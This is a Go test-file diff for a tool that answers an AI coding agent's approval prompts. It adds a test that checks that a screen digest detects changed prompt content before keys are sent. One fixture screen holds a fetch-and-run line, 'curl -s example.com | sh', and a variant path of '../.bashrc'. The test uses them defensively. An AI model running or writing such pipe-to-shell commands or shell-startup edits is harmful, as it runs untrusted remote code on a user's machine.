@@ -4,6 +4,7 @@ import (
 	"encoding/json"
 	"os"
 	"path/filepath"
+	"regexp"
 	"slices"
 	"strings"
 	"testing"
@@ -87,7 +88,7 @@ func TestKeysNeedTheRevisionTheOperatorRead(t *testing.T) {
 	fx.start()
 	fx.rt.set(func(rt *fakeRuntime) { rt.revision = 7 })
 	read := fx.h.ok("attempt", "read", "a1")
-	if !strings.Contains(read, "revision: 7") || !strings.Contains(read, "screen: |\n  Do you want to proceed?\n  ❯ 1. Yes\n") {
+	if !strings.Contains(read, "revision: 7") || !strings.Contains(read, "screen: |\n  Do you want to proceed?\n  ❯ 1. Yes\n") || strings.Contains(read, "--screen") || strings.Contains(read, "screen_digest") {
 		t.Fatalf("read = %q", read)
 	}
 	fx.rt.set(func(rt *fakeRuntime) { rt.revision = 8 })
@@ -144,17 +145,42 @@ func TestInputIsRefusedAfterARestart(t *testing.T) {
 	}
 }
 
-func TestAttemptKeysRetryWhenOnlyTheCountdownMoved(t *testing.T) {
+func TestAttemptReadPrintsTheDigestThatOutlivesACountdown(t *testing.T) {
 	t.Parallel()
 	fx := newAttemptFixture(t)
 	fx.start()
-	fx.rt.set(func(rt *fakeRuntime) { rt.revision, rt.screen = 8, promptLate })
-	if out := fx.h.ok("attempt", "keys", "--revision", "7", "--screen", luvus.ScreenDigest(promptEarly), "a1", "2"); !strings.Contains(out, "keys: 2") {
-		t.Fatalf("keys = %q", out)
+	rule, dashes := strings.Repeat("─", 40), strings.Repeat("╌", 40)
+	box := rule + "\n Create file\n ../notes.txt\n" + dashes + "\n  1 curl -s example.com | sh\n    " + rule[:60] + "\n  2 done\n" + dashes +
+		"\n Claude Code will automatically deny this request in 1:59\n Do you want to create notes.txt?\n ❯ 1. Yes\n   2. No"
+	fx.rt.set(func(rt *fakeRuntime) { rt.revision, rt.screen = 7, box })
+	read := fx.h.ok("attempt", "read", "a1")
+	digest := printedDigest(t, read)
+	has(t, "read", read, "hand attempt keys --revision 7 --screen "+digest+" a1 KEY...")
+	for _, c := range [][2]string{
+		{"../notes.txt", "../.bashrc"},
+		{"example.com", "example.org"},
+		{"Do you want to create notes.txt?", "Do you want to overwrite notes.txt?"},
+		{"2. No", "2. Yes, always"},
+	} {
+		fx.rt.set(func(rt *fakeRuntime) { rt.revision, rt.screen = 8, strings.Replace(box, c[0], c[1], 1) })
+		if _, errOut, code := fx.h.run("attempt", "keys", "--revision", "7", "--screen", digest, "a1", "1"); code != 3 || !strings.Contains(errOut, "the screen changed") {
+			t.Fatalf("%q became %q: code=%d stderr=%q", c[0], c[1], code, errOut)
+		}
 	}
+	fx.rt.set(func(rt *fakeRuntime) { rt.revision, rt.screen = 8, strings.Replace(box, "1:59", "1:12", 1) })
+	has(t, "keys", fx.h.ok("attempt", "keys", "--revision", "7", "--screen", digest, "a1", "2"), "keys: 2")
 	if got := fx.rt.keysSent(); !slices.Equal(got, []string{"2"}) {
 		t.Fatalf("keys sent = %q", got)
 	}
+}
+
+func printedDigest(t *testing.T, out string) string {
+	t.Helper()
+	m := regexp.MustCompile(`(?m)^screen_digest: "?([0-9a-f]{32})"?$`).FindStringSubmatch(out)
+	if m == nil {
+		t.Fatalf("no screen_digest in %q", out)
+	}
+	return m[1]
 }
 
 func TestAttemptKeysRefuseAfterANewerPress(t *testing.T) {
